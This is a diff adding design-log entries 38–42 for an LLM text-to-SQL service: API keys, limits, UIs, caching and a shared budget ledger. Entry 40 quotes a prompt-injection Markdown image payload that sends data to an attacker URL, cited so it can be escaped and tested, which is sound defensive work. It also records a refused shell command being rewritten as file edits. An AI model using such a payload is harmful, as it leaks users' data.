@@ -309,6 +309,104 @@ Everything that had only been tested against the temporary Postgres was re-run o
 - **Still open:** q041 numbers weekdays 1-7 in gold; Mistral used 0-6 with correct percentages. Same label artifact as entry 36, fixed with the next paid run.
 - **Interview angle:** "A regression gate is only as good as its baseline: comparing scores across different test sets is meaningless, and it nearly passed by luck."
 
+## Phase D: serving (2026-12-25)
+
+### 38. The HTTP API: least privilege, limits that fail the right way, every request audited
+- **Goal:** serve the engine over HTTP without giving up what Phases A–C built: safety, the audit trail, and the budget.
+- **Design:**
+  - `POST /v1/ask`, `POST /v1/feedback`, `GET /v1/queries/{id}`, `/healthz`, `/readyz` (FastAPI, `querycraft serve`).
+  - API keys: `qc_` + 256 random bits, stored as SHA-256 (migration `003_api_keys.sql`, schema `auth`). The admin role creates and revokes (`querycraft keys ...`); the service role can only read, and the API container never gets the admin URL. Revocation is an insert, so key history is append-only.
+  - Per-key rate limit (Redis fixed window, or in-process); per-user daily budget summed from `audit.queries`; answer cache keyed by question + prompt + glossary + model + data version.
+  - Failure policy chosen per control: limiter and cache fail open (they save money or stop abuse; the budget still caps spend), the budget check fails closed (503), auth backend down is 503.
+  - Cache hits are recorded in the audit trail too (`timings.cache_hit`), so "every question is stored" holds for free answers.
+  - Other users' questions return 404, not 403, so ids can't be probed.
+  - Budget and provider failures now carry `error_kind` on the result, mapped to 503 and 502.
+- **Pitfall caught while containerizing:** passing `LLM_MODEL: ${LLM_MODEL:-}` in compose would set the model to an empty string, and `LLM_FALLBACK_MODELS=""` means "no backups", silently disabling failover. Unset variables are now simply not passed, so the code's defaults apply.
+- **Verified by:**
+  - 17 unit tests (auth, cache normalization and invalidation, limits, fail-open/closed, error codes, ownership).
+  - 4 integration tests on Postgres (key lifecycle, the service role cannot insert, update or delete keys, HTTP requests audited with the key's user including cache hits, daily budget from the audit trail).
+  - Live: a real question took 5.0 s and cost $0.0003; the same question again was cached (0.1 ms, $0) despite different case and punctuation; the 4th request in a minute on a 3/min key got 429 with `Retry-After`; the same flow in containers with Redis.
+- **Interview angle:** "Each control fails in the direction of its purpose: things that save money fail open, the thing that limits money fails closed."
+
+### 39. Web UI: treat the model's output as hostile
+- **Goal:** a page an interviewer can use in ten seconds, without adding a frontend build or framework.
+- **Design:** plain HTML, CSS and JS served by the API (`/`, `/static/*`); key kept in `sessionStorage`; answer, table (numbers right-aligned), SQL with copy, assumptions, thumbs up/down, session history; light and dark themes, phone layout.
+- **Security:**
+  - The answer, SQL, column names and cell values all come from an LLM or the database, so they are untrusted. They are only written with `textContent`.
+  - A unit test fails the build if `innerHTML` and similar sinks appear in the script. It caught its first violation immediately: a code comment that contained the word.
+  - A strict CSP on UI paths only (`/docs` needs Swagger's CDN), `X-Frame-Options: DENY`, `nosniff`, `no-referrer`, and `Cache-Control: no-store` on API answers, which are per user.
+- **Checked in the browser:** desktop and phone layouts, light and dark themes, answered, clarify and invalid-key states, feedback recorded, no console or CSP errors.
+- **Fixes found while checking:** the logo squashed when the tagline wrapped on phones; wrapped example chips were centred. `HEAD /` returned 405, which uptime checkers would read as down; it now returns 200.
+- **Interview angle:** "In an LLM app the model is an untrusted input source like a user form: escape its output, and back that up with a CSP so a mistake can't become script execution."
+
+### 40. Streamlit UI: a product look, and Markdown as an exfiltration channel
+- **Goal:** a colorful, product-style UI an interviewer can use without reading docs.
+- **Design:**
+  - A client of the HTTP API, so keys, limits, budgets, cache and audit apply. The UI container has no DB or LLM credentials.
+  - Gradient hero, dataset KPI cards, topic cards with example questions, a chat with a status badge, cost, latency and cache flag.
+  - Chart, table (CSV) and SQL tabs, thumbs up/down, and a sidebar with connection status and session spend. Theme in `.streamlit/config.toml`.
+- **Automatic charts:** picked from the result's shape: hero number, line for dates, sorted bars for labels, ordered columns for integer codes, otherwise the table. One measure at a time (never two y-axes), with a selector when there are several.
+- **Security issue designed out:** Streamlit renders strings as Markdown. A prompt-injected answer such as `![x](https://attacker/?q=<data>)` would make every viewer's browser request that URL. All untrusted text goes through `md_escape`. A `streamlit.testing` test runs the app with an injected answer and checks it renders literally.
+- **Found while checking in the browser:**
+  - The chart overflowed the chat card.
+  - Bar labels were dropped when the chart was squeezed to fit its height (now it fits width only).
+  - The sidebar spend figure was truncated.
+  - A CSS selector targeted a test id this Streamlit version doesn't have, so example buttons kept the default style.
+  - A first-render glitch made the chat box 989 px tall after a viewport resize; a reload fixed it, and it does not happen at normal load.
+- **Pitfall:** the first containerization command was refused by a safety check (a long chained shell command it could not parse). Rewritten as separate file edits; nothing had run.
+- **Verified by:**
+  - 24 UI tests: chart shapes, escaping, client errors, and the app run end to end.
+  - In the browser: line, bar and clarify answers; table, CSV and feedback; cache hits shown as $0.
+  - The container stack: API, Redis and UI all healthy.
+- **Interview angle:** "Markdown is an output channel too: in an LLM app, rendering model text as Markdown can leak data through image URLs, so escape it like HTML."
+
+### 41. Cache under real traffic: single-flight, and letting users evict wrong answers
+- **Goal:** close two gaps in the answer cache that only show up with real users.
+  1. *Thundering herd:* 50 people asking the same new question at once all missed the cache and made 50 LLM calls.
+  2. *Sticky mistakes:* a wrong answer, once cached, was served to everyone for the full 24 h TTL.
+- **Design:**
+  - **Single-flight:** on a miss, the request takes `qc:lock:<key>` in Redis with `SET NX PX`; identical requests poll the cache every 0.2 s and get its answer for $0. The lock carries a random owner token and is released by a compare-and-delete Lua script, so a slow request whose lock expired can't delete the next holder's lock. It expires by itself after 90 s (longer than the LLM timeout), waiting is capped at 30 s, and if the leader fails the next waiter takes over. Works across API instances because the lock lives in Redis.
+  - **Eviction on thumbs-down:** every response records `qc:qid:<query id>` → (cache key, answer fingerprint). A -1 rating removes the entry only if it still holds that same answer, and writes `qc:rej:<key>` so the same SQL isn't cached again for one TTL. The fingerprint is status + SQL + clarifying question, not the prose, which the model rewords every time.
+  - Every cache step goes through one helper that logs and skips on error, so a Redis outage never fails a request (same fail-open rule as ADR 16).
+  - Observability: waiters are audited as cache hits with `timings.singleflight_wait`; `negative feedback` log lines carry `evicted`; `/v1/feedback` returns `cache_evicted`, which both UIs show.
+- **Why not compare against the audit row instead of a `qc:qid` index:** the audit trail can redact PII from the question and answer, so re-deriving the cache key from it could silently miss. The index records exactly what was served.
+- **Issues found while building:**
+  - Ruff B023 flagged a lambda capturing a loop variable in the lock loop. It was safe (called immediately), but the re-check now happens after the loop, inside the `try/finally` that releases the lock: simpler and one release path.
+  - The first eviction test failed with a `KeyError`: the fake key allows 3 questions a minute and the test asked 4, so the 4th was a 429. Eviction tests now use an allow-all limiter.
+  - The first live smoke test used a key with a $0 daily budget, to make spending impossible. Every request was refused, cache hits included, because limits run before the cache. That is the intended order (documented in API.md); the rerun used a tiny budget and only questions whose cache key was proven to exist in Redis, so no LLM call could happen.
+- **Test infrastructure:** a throwaway `redis-test` container (profile `test`, port 56379) next to `db-test`. `make test-integration` and CI start it and set `TEST_REDIS_URL`; the tests flush only that instance.
+- **Verified by:**
+  - 12 new unit tests: eviction (computed answer and cache hit), the same SQL not re-cached, thumbs-up, unknown and stale ids change nothing, 5 concurrent requests make 1 engine call, waiters take over after a failed leader, bounded wait on a stuck lock, single-flight off, lock ownership, expiry and thread safety; plus 1 UI client test for `cache_evicted`. Timing tests rerun 3 times, all passing.
+  - 3 new Redis integration tests: lock semantics on real Redis (an expired owner can't delete the new lock), **two API instances sharing one Redis answer 6 concurrent requests with one LLM call**, all audited with `singleflight_wait`; eviction plus the rejection marker in Redis.
+  - Live, free: a cached question asked with a temporary key ($0), then a thumbs-down returned `cache_evicted: true`, Redis went from 6 to 5 answers with 1 rejection marker, and the API logged `negative feedback ... evicted: true`. The temporary key was revoked.
+- **Interview angle:** "A cache in front of an LLM needs two things a plain cache doesn't: coalescing, because a miss is slow and expensive, and a way for users to invalidate, because a cached wrong answer is wrong for everyone."
+
+### 42. One budget for every instance, and connection pools
+- **Goal:** two blockers before running more than one API instance.
+  1. *The spend ledger was a JSON file.* Each instance (and each machine) kept its own total, so "$5 budget" would really mean $5 per instance.
+  2. *Every request opened new database connections*, paying a TCP + authentication handshake each time, with no bound on how many connections a traffic spike could open.
+- **Ledger design (migration 004):**
+  - `billing.llm_spend` gets one appended row per LLM call; the total is `SUM(cost_usd)`. Concurrent writers never overwrite each other (no read-modify-write), and every process sees one total.
+  - The service role can `INSERT` and `SELECT` only, so a compromised service can't reset its own spend; Grafana can read it.
+  - `check()` fails closed (`BudgetCheckUnavailableError`, a subclass of the budget error, so the existing "nothing sent, 503" path applies). `record()` after a call logs the amount on failure instead of hiding the answer.
+  - `LLM_SPEND_STORE=file|postgres`. The containers use postgres; the CLI joins with one line in `.env`.
+  - `querycraft spend` shows the total, and `querycraft spend import-file` carried over the existing $0.6583 (idempotent per file name).
+  - **Known bound, documented rather than engineered away:** calls that pass the check at the same moment can each proceed, so the overshoot is at most (calls in flight) × (one call's cost). A hard cap would reserve worst-case cost first (ADR 22).
+- **Pool design:**
+  - Two `psycopg_pool` pools (reader, app role) built at startup and closed on shutdown. Connections are checked on checkout, recycled every 30 min and closed after 5 idle minutes.
+  - Everything that touches Postgres now takes a *connector*: the CLI passes a URL (one connection per use) and the service passes `pool.connection`, so there's one code path.
+  - Row factories moved from the connection to the cursor, because a pooled connection is shared and a changed row factory would leak into the next borrower.
+  - No free connection within `DB_POOL_TIMEOUT_SECONDS` raises `PoolTimeout` → `error_kind="db"` → 503 + `Retry-After`. `/readyz` reports pool size, idle connections, waiting requests and errors.
+- **Real issue found while designing:** the engine opened its reader connection *before* the first LLM call and held it through every repair and LLM round-trip. Harmless with one connection per request, but with a pool it would cap concurrent questions at the pool size while the connections sat idle waiting for the model. The connection is now borrowed only around each SQL execution. A unit test checks the order (LLM call, then borrow, then return), and an integration test runs **6 concurrent questions on a pool of one connection**, all answered.
+- **Pitfalls:**
+  - The idempotent import first used `LOCK TABLE ... SHARE ROW EXCLUSIVE` to serialize concurrent imports. That mode needs UPDATE/DELETE rights the append-only role deliberately lacks; it uses a transaction-scoped advisory lock instead. Caught before running.
+  - A readiness test built the real service and failed on the missing LLM key (the client is built even if never called), then again because `Settings.model_copy` skips validation, so a plain string wasn't wrapped as `SecretStr`. The test passes a `SecretStr` placeholder, which is never sent anywhere.
+- **Verified by:**
+  - 8 unit tests: store selection, the postgres store needs the app DB, an unreadable total blocks the call and nothing is sent, a failed insert is logged with the amount, a DB outage becomes `error_kind="db"`, the connection is not held during the LLM call, and the API maps it to 503 + `Retry-After`.
+  - 7 integration tests: 50 concurrent writes lose nothing; two "instances" share one budget; the service can't UPDATE, DELETE or TRUNCATE the ledger, and Grafana can read but not write; the import runs once; 6 concurrent questions on a 1-connection pool; an exhausted pool fails in about 0.5 s as a db error; `/readyz` reports pools, and they're closed on shutdown.
+  - Live: migration 004 applied to the dev audit DB; the import moved $0.6583 and a second run added nothing; `querycraft spend` reads Postgres. Containers rebuilt (no volume; ledger in Postgres); `/readyz` shows both pools; 20 authenticated requests left Postgres with the same 1 app and 2 reader connections. No paid question was sent; the ledger write is covered by the integration tests.
+- **Interview angle:** "Shared limits need shared state: a per-process budget multiplies with every replica. And with a pool, what matters is how long you hold a connection, not how many you have: never hold one while waiting on an LLM."
+
 ---
 
 ## Template for new entries
